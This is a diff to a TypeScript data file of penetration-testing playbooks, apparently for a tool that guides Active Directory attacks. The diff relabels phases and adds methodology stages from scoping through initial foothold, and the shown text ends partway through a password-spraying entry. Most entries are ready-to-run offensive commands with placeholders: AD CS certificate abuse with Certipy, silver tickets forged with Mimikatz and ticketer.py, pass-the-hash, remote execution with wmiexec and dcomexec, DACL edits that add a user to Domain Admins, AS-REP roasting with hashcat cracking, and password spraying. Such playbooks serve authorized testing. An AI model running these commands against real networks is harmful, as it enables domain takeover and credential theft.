@@ -6,6 +6,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "ad-attacks",
     "title": "Active Directory Lateral Movement & Dominance",
+    "kind": "service",
     "category": "ad",
     "description": "Methodology for Active Directory post-foothold attacks. Covers DCSync NTDS password dumping, Pass-the-Hash, AD CS certificate template abuse, and Golden Tickets.",
     "triggers": {
@@ -103,6 +104,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "ad-domain-trusts-nopac",
     "title": "Advanced Active Directory (NoPac, PetitPotam, Trusts)",
+    "kind": "service",
     "category": "ad",
     "description": "Methodology for critical domain privilege escalation: NoPac sAMAccountName Spoofing (CVE-2021-42278/42287), PetitPotam AD CS Certificate Relay, Responder LLMNR Poisoning, and Cross-Forest Domain Trusts.",
     "triggers": {
@@ -124,7 +126,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "ad-responder-llmnr",
         "title": "LLMNR / NBT-NS Poisoning (Responder)",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "sudo responder -I tun0 -dwv -F"
@@ -241,6 +243,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "adcs",
     "title": "Active Directory Certificate Services (AD CS & Certipy)",
+    "kind": "service",
     "category": "ad",
     "description": "Comprehensive methodology from Orange Cyberdefense mindmap for auditing and exploiting AD CS certificate templates (ESC1-ESC8), Shadow Credentials, and Pass-the-Certificate.",
     "triggers": {
@@ -304,7 +307,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "adcs-esc1-request",
         "title": "ESC1 Template Request with Administrator UPN SAN",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "certipy req -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -ca '{{CA_NAME|CORP-CA}}' -template '{{TEMPLATE|UserTemplate}}' -upn 'administrator@{{DOMAIN|corp.local}}' -dc-ip {{TARGET}}"
@@ -344,7 +347,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "adcs-pass-the-certificate",
         "title": "Pass-the-Certificate & NTLM Hash Extraction",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "certipy auth -pfx administrator.pfx -dc-ip {{TARGET}}"
@@ -384,7 +387,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "adcs-shadow-credentials",
         "title": "Shadow Credentials Attack (msDS-KeyCredentialLink)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "certipy shadow auto -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -account '{{TARGET_ACCOUNT|DC$}}' -dc-ip {{TARGET}}"
@@ -427,6 +430,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "bloodhound",
     "title": "BloodHound Analysis & Attack Path Discovery",
+    "kind": "service",
     "category": "ad",
     "description": "Collect Active Directory relationship data using SharpHound or bloodhound-python, execute high-value Cypher queries to find shortest paths to Domain Admin, and abuse ACL relationships.",
     "triggers": {
@@ -565,7 +569,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "bloodhound-genericall-abuse",
         "title": "Abuse GenericAll / GenericWrite on Target User or Group",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "netexec smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN|corp.local}}' -M dacl -o ACTION=add-member TARGET_GROUP='Domain Admins' USER='{{USERNAME}}'"
@@ -604,6 +608,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "delegation-rbcd",
     "title": "Kerberos Delegation & RBCD Exploitation",
+    "kind": "service",
     "category": "ad",
     "description": "Methodology for Kerberos delegation vulnerabilities: Unconstrained Delegation (TGT harvesting), Constrained Delegation (S4U2Self/S4U2Proxy), and Resource-Based Constrained Delegation (RBCD).",
     "triggers": {
@@ -700,7 +705,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "delegation-s4u-impersonate",
         "title": "Constrained Delegation S4U Impersonation (impacket-getST)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "impacket-getST '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -spn 'cifs/{{TARGET}}' -impersonate Administrator -dc-ip {{TARGET}}"
@@ -741,6 +746,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "domain-persistence",
     "title": "Active Directory Domain Persistence",
+    "kind": "service",
     "category": "ad",
     "description": "High-impact Active Directory persistence mechanisms including Skeleton Key injection, DCShadow rogue DC replication, AdminSDHolder ACL backdoors, DSRM password sync, and SID History injection.",
     "triggers": {
@@ -912,6 +918,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "kerberos-tickets",
     "title": "Kerberos Tickets (Golden, Silver & Pass-the-Ticket)",
+    "kind": "service",
     "category": "ad",
     "description": "Deep exploitation guide for forging Golden Tickets (krbtgt), Silver Tickets (CIFS, HTTP, MSSQL, HOST, WSMAN), Pass-the-Ticket injection, and lateral movement using forged TGS/TGT tickets.",
     "triggers": {
@@ -934,7 +941,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "kerb-silver-ticket-impacket",
         "title": "Forge Silver Ticket for Target Service (Impacket ticketer.py)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "ticketer.py -nthash {{HASH}} -domain-sid {{DOMAIN_SID|S-1-5-21-...}} -domain {{DOMAIN|corp.local}} -spn cifs/{{TARGET_HOST|dc.corp.local}} -user-id 500 Administrator"
@@ -974,7 +981,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "kerb-silver-ticket-mimikatz",
         "title": "Forge Silver Ticket & Inject via Mimikatz (Windows)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "mimikatz.exe \"kerberos::golden /domain:{{DOMAIN|corp.local}} /sid:{{DOMAIN_SID|S-1-5-21-...}} /target:{{TARGET_HOST|dc.corp.local}} /service:cifs /rc4:{{HASH}} /user:Administrator /ptt\" exit"
@@ -1054,7 +1061,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "kerb-pass-the-ticket-linux",
         "title": "Pass-the-Ticket (PTT) Execution on Linux",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "export KRB5CCNAME=Administrator.ccache && netexec smb {{TARGET_HOST|dc.corp.local}} -k --use-kcache"
@@ -1094,6 +1101,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "lateral-movement",
     "title": "Active Directory Lateral Movement & Execution",
+    "kind": "service",
     "category": "ad",
     "description": "Methods and tools for moving laterally across Windows domain workstations and servers using PsExec, WMI, WinRM, Pass-the-Hash, Overpass-the-Hash, DCOM, and Scheduled Tasks.",
     "triggers": {
@@ -1117,7 +1125,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "lateral-pass-the-hash-smb",
         "title": "Pass-the-Hash (PTH) SMB & WMI Execution",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "netexec smb {{TARGET}} -u '{{USERNAME}}' -H '{{HASH}}' -d '{{DOMAIN|corp.local}}' -x 'whoami /priv'"
@@ -1155,7 +1163,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "lateral-wmiexec-interactive",
         "title": "WMI Execution via Impacket (Stealthy, No Service Created)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "wmiexec.py '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}'"
@@ -1195,7 +1203,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "lateral-dcom-exec",
         "title": "DCOM Remote Execution (MMC20.Application / ShellWindows)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "dcomexec.py '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}' -object MMC20"
@@ -1235,7 +1243,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "lateral-scheduled-tasks",
         "title": "Remote Scheduled Task Execution (Schtasks / Atexec)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "atexec.py '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}' 'whoami'"
@@ -1274,8 +1282,2323 @@ export const PLAYBOOKS: Playbook[] = [
     ]
   },
   {
+    "id": "phase-00-prep",
+    "title": "Preparation",
+    "kind": "methodology",
+    "description": "Engagement scoping, network range validation, tool setup, note initialization, and credential database provisioning.",
+    "triggers": {},
+    "order": 0,
+    "techniques": [
+      {
+        "id": "prep-scope-verification",
+        "title": "Verify Scope Boundaries",
+        "phase": "recon",
+        "commands": [
+          {
+            "title": "Record In-Scope Target IP Range",
+            "cmd": "echo \"{{TARGET}}\" >> in_scope_targets.txt",
+            "note": "Save authorized targets to project tracking file."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "prep-ip-ranges",
+            "note": "Verify route reachability after scope confirmation"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Written authorization and Rules of Engagement (RoE) document"
+        ],
+        "purpose": "Ensure testing activities strictly adhere to agreed IP ranges, domains, and exclusions to prevent unauthorized system disruption.",
+        "whatToLookFor": [
+          "Explicit CIDR ranges and domain names",
+          "Excluded critical production infrastructure (OT, domain root DCs, medical devices)",
+          "Permitted test times and emergency stop contacts"
+        ],
+        "playbookId": "phase-00-prep",
+        "triggers": {}
+      },
+      {
+        "id": "prep-ip-ranges",
+        "title": "IP Ranges & Network Routing",
+        "phase": "recon",
+        "commands": [
+          {
+            "title": "Check Route to Target Segment",
+            "cmd": "ip route get {{TARGET}}",
+            "note": "Confirm default gateway or dedicated VPN tunnel interface routes to target."
+          },
+          {
+            "title": "Single Probe Ping",
+            "cmd": "ping -c 2 -W 1 {{TARGET}}",
+            "note": "ICMP echo check (note: ICMP may be filtered by firewalls)."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "prep-cred-db",
+            "note": "Prepare database for storing recovered hashes and tokens"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Active VPN connection or direct local segment access"
+        ],
+        "purpose": "Validate connectivity to assigned target ranges through VPN or local interface.",
+        "whatToLookFor": [
+          "Correct tun0 or eth0 interface routing",
+          "Subnet mask and broadcast boundaries"
+        ],
+        "playbookId": "phase-00-prep",
+        "triggers": {}
+      },
+      {
+        "id": "prep-cred-db",
+        "title": "Credential Database & Storage",
+        "phase": "recon",
+        "commands": [
+          {
+            "title": "Initialize NetExec Workspace",
+            "cmd": "nxc smb --init-db",
+            "note": "Initialize or verify local NetExec SQLite backend."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "host-disc-tcp",
+            "note": "Proceed to network discovery once workspace is initialized"
+          }
+        ],
+        "priority": "medium",
+        "prerequisites": [
+          "Local workstation readiness"
+        ],
+        "purpose": "Establish secure local storage for discovered usernames, plaintext passwords, hashes, Kerberos tickets, and private keys.",
+        "whatToLookFor": [
+          "Encrypted storage for high-value client credentials",
+          "Consistent credential normalization (DOMAIN\\Username vs Username@domain)"
+        ],
+        "playbookId": "phase-00-prep",
+        "triggers": {}
+      }
+    ]
+  },
+  {
+    "id": "phase-01-host-discovery",
+    "title": "Host Discovery",
+    "kind": "methodology",
+    "description": "Identify live systems, active IP addresses, open TCP/UDP transport ports, OS signatures, and preliminary service fingerprints.",
+    "triggers": {},
+    "order": 1,
+    "techniques": [
+      {
+        "id": "host-disc-syn-sweep",
+        "title": "TCP SYN Ping / Sweep",
+        "phase": "recon",
+        "commands": [
+          {
+            "title": "Nmap Fast SYN Discovery",
+            "cmd": "sudo nmap -sn -PS21,22,80,443,445,3389 {{TARGET}} -oN hosts_alive.txt",
+            "note": "Discover live hosts using common port SYN probes without port scanning."
+          },
+          {
+            "title": "Nmap Top 1000 TCP Scan",
+            "cmd": "sudo nmap -sS -sV -T4 --open -oN initial_tcp_{{TARGET}}.txt {{TARGET}}",
+            "note": "Scan top 1000 ports with version detection and default timing."
+          }
+        ],
+        "produces": [
+          {
+            "type": "host-alive",
+            "title": "Live Host Confirmed"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "host-disc-all-tcp",
+            "note": "Uncover non-standard high ports and administration consoles"
+          },
+          {
+            "type": "leadsTo",
+            "target": "host-disc-service-enum",
+            "note": "Fingerprint exact service software banners"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Network layer access"
+        ],
+        "purpose": "Quickly identify responsive hosts in target subnet without completing full 3-way handshakes.",
+        "whatToLookFor": [
+          "Responsive host IPs",
+          "Filtered vs Closed ports (firewall presence)",
+          "Common core ports: 22 (SSH), 80/443 (Web), 445 (SMB), 3389 (RDP)"
+        ],
+        "playbookId": "phase-01-host-discovery",
+        "triggers": {}
+      },
+      {
+        "id": "host-disc-all-tcp",
+        "title": "Full TCP Range (1-65535)",
+        "phase": "recon",
+        "commands": [
+          {
+            "title": "Nmap Full Port Range",
+            "cmd": "sudo nmap -p- -sS --min-rate 1000 -T4 -oN all_ports_{{TARGET}}.txt {{TARGET}}",
+            "note": "Fast full port scan to ensure no obscure services are missed."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "host-disc-udp",
+            "note": "Check for UDP services like SNMP, DNS, TFTP"
+          }
+        ],
+        "priority": "medium",
+        "prerequisites": [
+          "Host confirmed live"
+        ],
+        "purpose": "Detect hidden services, developer consoles, and backup ports hosted on non-standard high ports.",
+        "whatToLookFor": [
+          "High HTTP ports (8000, 8080, 8443, 8888, 9000)",
+          "Internal DB / cache ports (6379, 9200, 27017, 5000)"
+        ],
+        "playbookId": "phase-01-host-discovery",
+        "triggers": {}
+      },
+      {
+        "id": "host-disc-udp-top",
+        "title": "Top UDP Services Sweep",
+        "phase": "recon",
+        "commands": [
+          {
+            "title": "Nmap Top UDP Scan",
+            "cmd": "sudo nmap -sU --top-ports 50 --open -sV -oN udp_top_{{TARGET}}.txt {{TARGET}}",
+            "note": "Scan top 50 high-impact UDP ports."
+          }
+        ],
+        "produces": [
+          {
+            "type": "snmp-detected",
+            "title": "SNMP Port 161 Detected"
+          },
+          {
+            "type": "ntp-detected",
+            "title": "NTP/Time Port 123 Detected"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "host-disc-os-detection",
+            "note": "Determine OS kernel and TCP stack details"
+          }
+        ],
+        "priority": "medium",
+        "prerequisites": [
+          "Host confirmed live"
+        ],
+        "purpose": "Discover critical UDP daemons such as SNMP (161), DNS (53), TFTP (69), NTP/Time (123), and IPMI (623).",
+        "whatToLookFor": [
+          "UDP 161 (SNMP community string extraction)",
+          "UDP 123 (W32Time Timeroasting vulnerability)",
+          "UDP 623 (IPMI cipher 0 or hash extraction)"
+        ],
+        "playbookId": "phase-01-host-discovery",
+        "triggers": {}
+      },
+      {
+        "id": "host-disc-os-detection",
+        "title": "OS Detection & TCP Fingerprint",
+        "phase": "recon",
+        "commands": [
+          {
+            "title": "Nmap OS Detection & Safe Scripts",
+            "cmd": "sudo nmap -O -sC -sV -p 22,80,135,139,445,3389 {{TARGET}} -oN os_detect_{{TARGET}}.txt",
+            "note": "Perform active OS detection and safe NSE service scripts."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "perhost-smb-enum",
+            "note": "Transition to deep service-specific discovery"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Open TCP/UDP ports detected"
+        ],
+        "purpose": "Ascertain whether the target runs Windows (Desktop / Server) or Linux distribution via TTL analysis and Nmap OS fingerprints.",
+        "whatToLookFor": [
+          "TTL ~128 (Windows) vs TTL ~64 (Linux/UNIX)",
+          "Specific Windows Server builds (e.g. 2016, 2019, 2022)",
+          "Linux distribution (Ubuntu, Debian, RHEL, CentOS)"
+        ],
+        "playbookId": "phase-01-host-discovery",
+        "triggers": {}
+      }
+    ]
+  },
+  {
+    "id": "phase-02-per-host",
+    "title": "Per-Host Enumeration",
+    "kind": "methodology",
+    "description": "Deep protocol-specific enumeration across DNS, SMB, RPC, LDAP, HTTP/HTTPS, WinRM, MSSQL, and secondary network services.",
+    "triggers": {},
+    "order": 2,
+    "techniques": [
+      {
+        "id": "perhost-smb-enum",
+        "title": "SMB Null Session & Share Enumeration",
+        "phase": "enumeration",
+        "triggers": {
+          "ports": [
+            445,
+            139
+          ],
+          "services": [
+            "smb",
+            "microsoft-ds",
+            "netbios-ssn"
+          ]
+        },
+        "commands": [
+          {
+            "title": "NetExec SMB Null Session & Share Check",
+            "cmd": "nxc smb {{TARGET}} -u '' -p '' --shares",
+            "note": "Test anonymous credentials and list share access permissions."
+          },
+          {
+            "title": "NetExec Guest Session Share Check",
+            "cmd": "nxc smb {{TARGET}} -u 'guest' -p '' --shares",
+            "note": "Test guest credentials which often have read access to non-default shares."
+          },
+          {
+            "title": "smbclient Interactive Anonymous Connection",
+            "cmd": "smbclient -N -L //{{TARGET}}/",
+            "note": "List all public shares anonymously via smbclient."
+          },
+          {
+            "title": "Check SMB Signing Policy",
+            "cmd": "nxc smb {{TARGET}} --gen-relay-list smb_signing_disabled.txt",
+            "note": "Verify if SMB signing is disabled or not required (enables NTLM relay attacks)."
+          }
+        ],
+        "produces": [
+          {
+            "type": "smb-available",
+            "title": "SMB Service Available"
+          },
+          {
+            "type": "writable-smb-share",
+            "title": "Writable SMB Share Discovered"
+          },
+          {
+            "type": "smb-signing-disabled",
+            "title": "SMB Signing Not Required"
+          }
+        ],
+        "edges": [
+          {
+            "type": "enables",
+            "target": "foothold-anon-access",
+            "note": "Enables anonymous file downloads"
+          },
+          {
+            "type": "leadsTo",
+            "target": "cred-attack-hunting",
+            "note": "Inspect accessible files for passwords and scripts"
+          },
+          {
+            "type": "leadsTo",
+            "target": "perhost-rpc-enum",
+            "note": "Extract domain users and groups via MSRPC"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Port 445 or 139 open"
+        ],
+        "purpose": "Query SMB service for unauthenticated share access, guest permissions, password policies, and OS build information.",
+        "whatToLookFor": [
+          "READ or WRITE permissions on non-default shares (e.g., Development, Public, Backups, IT, HR)",
+          "SMB Signing: False (critical NTLM relay vector)",
+          "Windows OS version, domain name, and computer NetBIOS name"
+        ],
+        "playbookId": "phase-02-per-host"
+      },
+      {
+        "id": "perhost-rpc-enum",
+        "title": "MSRPC Null Session & RID Cycling",
+        "phase": "enumeration",
+        "triggers": {
+          "ports": [
+            135,
+            445
+          ]
+        },
+        "commands": [
+          {
+            "title": "NetExec RID Cycling (Anonymous)",
+            "cmd": "nxc smb {{TARGET}} -u '' -p '' --rid-brute 500-2000",
+            "note": "Brute-force Relative Identifiers (RIDs) to enumerate domain or local user accounts."
+          },
+          {
+            "title": "rpcclient Null Session Query",
+            "cmd": "rpcclient -U '' -N {{TARGET}} -c 'enumdomusers; enumdomgroups; querydominfo'",
+            "note": "Connect via rpcclient to dump domain users, groups, and domain info."
+          }
+        ],
+        "produces": [
+          {
+            "type": "users-discovered",
+            "title": "Valid Usernames Discovered"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "foothold-asrep-roast",
+            "note": "Check discovered users for Kerberos pre-auth disabled"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Port 135 or 445 open"
+        ],
+        "purpose": "Query SAMR and LSA RPC interfaces without credentials to extract valid usernames, group memberships, and domain SIDs.",
+        "whatToLookFor": [
+          "List of active domain or local user accounts",
+          "Disabled vs Active accounts",
+          "Domain SID for silver/golden ticket forging or BloodHound analysis"
+        ],
+        "playbookId": "phase-02-per-host"
+      },
+      {
+        "id": "perhost-ldap-enum",
+        "title": "LDAP RootDSE & Anonymous Bind",
+        "phase": "enumeration",
+        "triggers": {
+          "ports": [
+            389,
+            636,
+            3268
+          ]
+        },
+        "commands": [
+          {
+            "title": "Dump LDAP RootDSE Naming Contexts",
+            "cmd": "ldapsearch -x -H ldap://{{TARGET}} -s base namingContexts",
+            "note": "Extract the root domain DN (e.g. DC=corp,DC=local)."
+          },
+          {
+            "title": "Test Anonymous LDAP Bind",
+            "cmd": "nxc ldap {{TARGET}} -u '' -p ''",
+            "note": "Verify if LDAP allows anonymous directory browsing."
+          }
+        ],
+        "produces": [
+          {
+            "type": "ad-detected",
+            "title": "Active Directory Domain Detected"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "ad-enum-users",
+            "note": "Perform comprehensive AD queries once domain credentials are secured"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Port 389 or 636 open"
+        ],
+        "purpose": "Extract domain naming context, domain controllers, supported SASL mechanisms, and anonymous directory data.",
+        "whatToLookFor": [
+          "Fully Qualified Domain Name (FQDN) from namingContexts",
+          "Forest functional level and domain controller computer names"
+        ],
+        "playbookId": "phase-02-per-host"
+      },
+      {
+        "id": "perhost-http-tech",
+        "title": "Web Tech Stack & Content Discovery",
+        "phase": "enumeration",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443
+          ]
+        },
+        "commands": [
+          {
+            "title": "WhatWeb Technology Fingerprint",
+            "cmd": "whatweb -a 3 http://{{TARGET}}",
+            "note": "Fingerprint CMS, server headers, cookies, and underlying framework versions."
+          },
+          {
+            "title": "Directory & File Fuzzing with ffuf",
+            "cmd": "ffuf -u http://{{TARGET}}/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -mc 200,204,301,302,307,401,403 -fc 404",
+            "note": "Discover administration portals, backup archives, configuration files, and API routes."
+          },
+          {
+            "title": "Virtual Host (VHost) Fuzzing",
+            "cmd": "ffuf -u http://{{TARGET}} -H 'Host: FUZZ.{{DOMAIN|corp.local}}' -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -fs 0",
+            "note": "Identify hidden virtual hosts routed through same web server IP."
+          }
+        ],
+        "produces": [
+          {
+            "type": "web-admin-portal",
+            "title": "Admin Login Portal Discovered"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "foothold-default-creds",
+            "note": "Try vendor default passwords on discovered portals"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "HTTP (80/8080) or HTTPS (443/8443) open"
+        ],
+        "purpose": "Identify web server engines, frameworks (PHP, ASP.NET, Spring, Django), hidden directories, admin panels, and APIs.",
+        "whatToLookFor": [
+          "Login portals, admin dashboards (e.g. /admin, /wp-admin, /manager/html)",
+          "API documentation (/swagger, /api/v1, /graphql)",
+          "Exposed git repositories (/.git/HEAD) or environment files (/.env)"
+        ],
+        "playbookId": "phase-02-per-host"
+      },
+      {
+        "id": "perhost-winrm-check",
+        "title": "WinRM Remote Management Check (5985/5986)",
+        "phase": "enumeration",
+        "triggers": {
+          "ports": [
+            5985,
+            5986
+          ]
+        },
+        "commands": [
+          {
+            "title": "NetExec WinRM Protocol Banner Check",
+            "cmd": "nxc winrm {{TARGET}}",
+            "note": "Interrogate WinRM service for Windows OS and computer name."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-winrm",
+            "note": "Obtain PowerShell shell immediately if credentials are known"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Port 5985 or 5986 open"
+        ],
+        "purpose": "Check if PowerShell Remoting / Windows Remote Management endpoint is active and listening for credentials.",
+        "whatToLookFor": [
+          "WinRM service responsive (allows instant interactive shell once credentials are obtained)"
+        ],
+        "playbookId": "phase-02-per-host"
+      },
+      {
+        "id": "perhost-mssql-check",
+        "title": "MSSQL Instance Enumeration (Port 1433)",
+        "phase": "enumeration",
+        "triggers": {
+          "ports": [
+            1433
+          ]
+        },
+        "commands": [
+          {
+            "title": "NetExec MSSQL Instance Check",
+            "cmd": "nxc mssql {{TARGET}}",
+            "note": "Query MSSQL browser and instance metadata."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-mssql",
+            "note": "Execute queries and enable xp_cmdshell if credentials work"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Port 1433 open"
+        ],
+        "purpose": "Query Microsoft SQL Server for instance names, authentication modes (SQL auth vs Windows integrated), and default accounts.",
+        "whatToLookFor": [
+          "SQL Server version (2012, 2016, 2019, 2022)",
+          "Named instances or non-default ports"
+        ],
+        "playbookId": "phase-02-per-host"
+      }
+    ]
+  },
+  {
+    "id": "phase-03-foothold",
+    "title": "Initial Foothold",
+    "kind": "methodology",
+    "description": "Exploit unauthenticated vulnerabilities, default credentials, password sprays, AS-REP roasting, or web flaws to obtain first shell or account.",
+    "triggers": {},
+    "order": 3,
+    "techniques": [
+      {
+        "id": "foothold-anon-access",
+        "title": "Exploit Anonymous Access",
+        "phase": "foothold",
+        "triggers": {
+          "requiresAnyFindings": [
+            "writable-smb-share",
+            "smb-available",
+            "ftp-anon"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Recursively Mirror SMB Share",
+            "cmd": "smbclient //{{TARGET}}/Public -N -c 'prompt OFF; recurse ON; mget *'",
+            "note": "Download all accessible documents and scripts for offline secrets hunting."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-attack-hunting",
+            "note": "Analyze downloaded data for valid login secrets"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Anonymous read permission confirmed on SMB, FTP, or NFS"
+        ],
+        "purpose": "Download files from unprotected SMB shares, FTP roots, or NFS exports to recover cleartext credentials or private keys.",
+        "whatToLookFor": [
+          ".config, .kdbx, .pfx, id_rsa, web.config, unattend.xml, password backup spreadsheets"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-default-creds",
+        "title": "Test Default & Vendor Credentials",
+        "phase": "foothold",
+        "commands": [
+          {
+            "title": "Tomcat Default Credential Check",
+            "cmd": "curl -s -u admin:admin http://{{TARGET}}:8080/manager/html | grep -i 'Tomcat Web Application Manager'",
+            "note": "Test default Tomcat manager credentials for WAR deployment RCE."
+          },
+          {
+            "title": "MSSQL SA Default Password Test",
+            "cmd": "nxc mssql {{TARGET}} -u 'sa' -p 'sa' -p 'Password123!' -p ''",
+            "note": "Test SA account with common factory passwords."
+          }
+        ],
+        "produces": [
+          {
+            "type": "valid-credential",
+            "title": "Valid Credential Discovered"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "Determine scope of access with newly discovered credential"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Admin portal or database service discovered"
+        ],
+        "purpose": "Test known vendor defaults on administrative services (Tomcat manager:admin, Jenkins, Grafana admin:admin, MSSQL sa:sa).",
+        "whatToLookFor": [
+          "HTTP 200 OK on authenticated endpoints",
+          "Pwn3d! status indicator in NetExec"
+        ],
+        "playbookId": "phase-03-foothold",
+        "triggers": {}
+      },
+      {
+        "id": "foothold-asrep-roast",
+        "title": "AS-REP Roasting on Discovered Usernames",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            88
+          ]
+        },
+        "commands": [
+          {
+            "title": "AS-REP Roast with impacket-GetNPUsers",
+            "cmd": "impacket-GetNPUsers '{{DOMAIN|corp.local}}/' -usersfile users.txt -format hashcat -outputfile asrep.hashes -dc-ip {{TARGET}} -no-pass",
+            "note": "Query domain controller for AS-REP hashes for all candidate usernames without authenticating."
+          },
+          {
+            "title": "NetExec AS-REP Roast",
+            "cmd": "nxc ldap {{TARGET}} -u users.txt -p '' --asreproast asrep_nxc.txt",
+            "note": "Run AS-REP roast check across user list using NetExec."
+          },
+          {
+            "title": "Crack Recovered AS-REP Hashes",
+            "cmd": "hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt -o cracked_asrep.txt",
+            "note": "Crack Kerberos 5 AS-REP etype 23 hashes offline."
+          }
+        ],
+        "produces": [
+          {
+            "type": "asrep-hash",
+            "title": "AS-REP Hash Recovered"
+          },
+          {
+            "type": "valid-domain-cred",
+            "title": "Valid Domain User Discovered"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "Validate cracked user credentials across SMB, LDAP, WinRM"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Kerberos port 88 active",
+          "Target domain name known",
+          "Candidate username list available"
+        ],
+        "purpose": "Request encrypted AS-REP responses for domain user accounts with DONT_REQ_PREAUTH set, crackable offline with Hashcat.",
+        "whatToLookFor": [
+          "$krb5asrep$23$ hash strings successfully saved to output file",
+          "Cracked plaintext passwords in cracked_asrep.txt"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-spraying",
+        "title": "Targeted Password Spraying",
+        "phase": "foothold",
+        "commands": [
+          {
+            "title": "Inspect Password Lockout Policy First",
+            "cmd": "nxc smb {{TARGET}} -u '' -p '' --pass-pol",
+            "note": "Confirm Account Lockout Threshold before spraying to avoid locking enterprise accounts."
+          },
+          {
+            "title": "Spray Single Password via NetExec",
+            "cmd": "nxc smb {{TARGET}} -u users.txt -p 'Spring2024!' --continue-on-success",
+            "note": "Spray single password against SMB service across all usernames."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "Test successful credentials across all administrative interfaces"
+          }
+        ],
+        "priority": "medium",
+        "prerequisites": [
+          "User account list",
+          "Domain password lockout policy verified"
+        ],
